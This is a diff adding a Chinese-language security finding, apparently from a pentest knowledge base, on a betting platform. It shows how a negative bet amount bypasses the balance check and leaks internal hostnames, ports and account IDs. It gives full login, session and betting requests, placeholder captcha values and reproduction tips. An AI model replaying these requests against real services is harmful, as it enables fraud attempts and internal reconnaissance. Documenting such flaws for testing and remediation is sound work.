@@ -1,0 +1,93 @@
+# /lgw 下注 betCartAmountSum 负值绕过余额校验门，直通内部 ACS 记账微服务（附内网主机名/端口/账户号泄露）
+
+## 与近邻条目的关系（先读，避免重复劳动）
+- kb#587（`lgs-tcg-网关两条内网出站面-host-port-硬编码判定…`，polarity=**negative**）：同为 `/lgw/orders/betting` → `TCG-ACSV2-01:7001` 这条出站面，但结论是 **host:port 硬编码、不构成 SSRF 扩面**，其用法里也顺手用了 `betCartAmountSum:-2`。
+- **本条**（polarity=positive，business-logic）：换个角度把同一现象坐实——**本地余额校验门被金额符号绕过**（正控如实拦截、负值直接放行到下游），并把未捕获的下游异常当成内网拓扑/账户标识泄露面。两件事互不冲突：SSRF 维度判死（#587），校验绕过维度成立（本条）。
+- 下游「负额在更后段被拒」的细节见 kb#587 与本文 D 节；不要重复刷大规模变体。
+
+## 前置（自有账号，两键 + 会话桥接）
+```
+1) GET  /wps/session/key/rsa?t=<ms>            Header: Merchant: <merchant>   → 256 字节 hex 模数
+2) POST /wps/session/login                     Header: Merchant / Device: web / Language: CN / Encryption: <RSA信封> / X-RSA: <模数>
+        body {"username":"<自有号>","password":"<口令>","geetestChallenge":"abc","geetestSeccode":"def|jordan"}
+   → 200 / 317B {"success":true,"value":{"id":<customerId>,"userName":"<号>","token":"<BARE_TOKEN>"}}
+3) POST /lgw/sessions   Header: Merchant
+        body {"token":"<BARE_TOKEN>","merchant":"<merchant>"}   → 200 / 0B（/wps 与 /lgw 共用会话存储）
+4) GET  /lgw/numeros/near?gameId=<gid>         Header: Merchant + Authorization: <BARE_TOKEN>（**无 Bearer**）
+   → 200 / 2110B，取 currentNumero.numero（嵌套结构）与 isSale=true
+```
+要点：`Authorization` 头里放**裸 token**（不加 `Bearer`）；`curl --noproxy '*' -4`，单线程间隔 ≥1.3s。
+
+## A. 正控：余额门如实生效
+```
+POST /lgw/orders/betting?rqts=<ms>
+Merchant: <merchant>   Device: web   Language: CN
+Authorization: <BARE_TOKEN>
+Content-Type: application/json
+
+{"gameId":307,"currentNumero":"202611091119","winningStop":false,"abandoning":false,
+ "betCartAmountSum":1,"chase":false,"device":"WEB","orderType":1,"quickChase":false,
+ "prizeModeId":3,"bettingSlipString":"0~0~2071~1~0~1~~1"}
+```
+→ `HTTP 500`，106B，`{"success":false,"errorCode":"ACS_AVAILABLE_BALANCE_NOT_ENOUGH",...}`
+判读：slip 已解析通过，请求卡在**本地 ACS 余额门**（余额不足）。
+
+## B. 绕过：同一请求体只改金额符号
+同一个体，`betCartAmountSum: -1` →
+→ `HTTP 500`，222B
+```json
+{"success":false,"errorCode":"UNKNOWN_ERROR",
+ "message":"POST http://TCG-ACSV2-01:7001/ac-service-service/resources/transactions/bookTransactions_advanced/<accountId> returned a response status of 500 Internal Server Error"}
+```
+同构复现：`-1 / -2 / -100 / 0 / "-1"(字符串) / -0.01` 共 12+ 发，响应体 **md5 全同 9ad94ffc6c4e**。
+⇒ 余额门未执行，请求被**直接转发至内部 ACS 记账微服务**；回显泄露：
+- 内部主机名 `TCG-ACSV2-01`
+- 内部端口 `7001`
+- 内部服务路径 `/ac-service-service/resources/transactions/bookTransactions_advanced/`
+- **真实资金账户 accountId**（服务端会话 SAFE_BOX 账户，不随 gameId 变）
+
+## C. 判别实验：绕过只由符号决定，与 slip 注额无关
+`sum=-1` 与 `sum=0`，各配 `bettingSlipString` 末段 amount = `1` / `0` / `""`（8 段变 `..."0~0~2071~1~0~1~~0"` 与 `..."0~0~2071~1~0~1~~"`）三种取值 →
+**三份响应体 md5 全部 9ad94ffc6c4e** ⇒ 本地余额门未被执行，与 slip 内注额取值完全无关。
+
+## D. 下游签名校验（负额在更后段才被拒，说明「未落记账」是下游兜住的）
+| 变体 | 响应 |
+|---|---|
+| `sum=-1` 且 slip amount = `-1` / `-100`（含 multiple=2） | 500 / 104B `single bet price must be positive.` |
+| `sum=-1` 且 multiple=0 | 500 / 111B `Betting amount of items must be positive.` |
+| slip amount = `0.01` | 500 / 103B `single bet price can not be float` |
+| 真实期号填进 series 段 | 500 / 134B `ILLEGAL_SERIES_IN_GAME`（Elott 模式 series 规范值为 0） |
+
+## E. 兄弟端点
+- `/lgw/orders/betting/two_side`（数组体同 body）→ 回显与单条**逐字节同构**（同一校验路径）。
+- `/lgw/orders/betting/mmc` → 500 / 107B `ILLEGAL_BETTING_ARGUMENT_ERROR "game(307) is not support to bet"`；假名 `mmcZZZ9q7` → 500 / 160B `null for uri`（路由真实性对照）。
+- `massive_betting` / `massive_betting_new` / `massive_betting_bit`（FormData）→ 恒 500 / 45B `{"success":false,"errorCode":"UNKNOWN_ERROR"}`（参数结构不匹配，未触达记账）。
+
+## F. 未产生任何记账（双口径回读，必须做）
+全部 5 轮前后：
+```
+GET /lgw/accounts?prizeMode=Elott                → 恒 200 / 61B  {"activeFlag":1,"balance":0,"availBalance":0}  (md5 f9053aa016dd)
+GET /wps/v2/wallets/balance                      → 恒 200 / 332B {"accountId":<id>,"availBalance":0,"balance":"0","sumBalance":0,"mainWalletBalance":0}  (md5 2461fae1df1c)
+GET /lgw/orders/today                            → 恒 200 / 33B  {"orders":null,"orderSumTO":null}
+```
+ACS 侧对负/零额交易返回 500，未落单。
+
+## 影响判定
+1. **本地余额校验门被符号绕过**（validate control 失效）：负/零额下注请求直达内部记账微服务，资金校验责任完全甩给下游。
+2. **内网拓扑 + 账户标识泄露**：未捕获的下游异常直出，回显内部主机名、端口、内部服务路径、真实资金 accountId。
+3. **不主张资金损失**：本轮未见记账落地（F 节双口径恒等、orders/today 恒空），定性为**校验绕过 + 信息泄露**。
+
+## 证伪条件
+- 若 `betCartAmountSum=-1` 也返回 `ACS_AVAILABLE_BALANCE_NOT_ENOUGH`；或任一负/零额变体产生 `orderMasterId` / 订单记录 / 双口径余额增记 ⇒ 上述判定不成立。
+- 本轮 ~35 发全部与判定一致。
+
+## 失败时的常见原因
+1. **token 带了 `Bearer`** → 会话不认；本族 `Authorization` 放裸 token。
+2. **跳过 `/lgw/sessions` 桥接** → /wps 的 token 在 /lgw 侧不生效。
+3. **`currentNumero` 用过期期号 / `isSale=false`** → 落封盘错误，拿不到余额门语义；先 `/lgw/numeros/near` 取实时值。
+4. **`betCartAmountSum` 传字符串以外的怪值**（如 `null`）→ 落参数绑定错误，不是绕过。
+5. **只看 HTTP 500 就当失败** → 本族以 500 + errorCode/message 表达业务语义；判据是「errorCode 从 `ACS_AVAILABLE_BALANCE_NOT_ENOUGH` 翻成 `UNKNOWN_ERROR` + 回显内部 URL」。
+6. **没做 F 双口径回读** → 无法证明「未记账」，会把校验绕过错报成资金损失。
+
+## 纪律
+只用自有账号与最小注额；不追刷记账落地、不做真实资金写；一旦出现 orderMasterId / 余额增记立即停止并记录。
